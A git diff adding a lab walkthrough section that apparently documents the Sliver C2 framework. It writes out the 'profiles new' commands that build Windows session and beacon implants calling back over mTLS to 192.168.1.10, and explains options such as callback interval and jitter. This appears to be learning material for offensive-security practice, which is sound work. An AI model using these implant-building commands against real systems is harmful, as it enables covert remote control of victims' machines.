@@ -59,4 +59,22 @@ Although nothing else should be running it is important to check that there are 
 
 ![image](https://github.com/user-attachments/assets/79c3170a-3ca1-4b3d-854a-b9837fdd3f35)
 
+***
+# Task 2 Creating and using implants:
 
+First off we need to create a profile. We can do so by entering `profiles new --mtls 192.168.1.10 --format exe --os windows --arch amd64 windows-session` into the command line
+
+Breakdown of the options (from the google doc):
+- new: to tell Sliver we want to create a new profile
+- mtls: the type of communication channel to be used
+- format: the type of implant
+- os: the targeted operating system
+- arch: the architecture used by our targeted system
+- windows-session: the name of our new profile (it could be anything of your choice)
+
+Next we need to make the beacon profile which is done by entering `profiles new beacon --mtls 192.168.1.10 --format exe --seconds 5 --jitter 3 --os windows --arch amd64 windows-beacon`
+
+Breakdown of the new options (from the google doc):
+- seconds: duration to connect back to the C2
+- jitter: randomize the call back to home
+- windows-beacon: the name used for this profile (it could be anything of your choice)
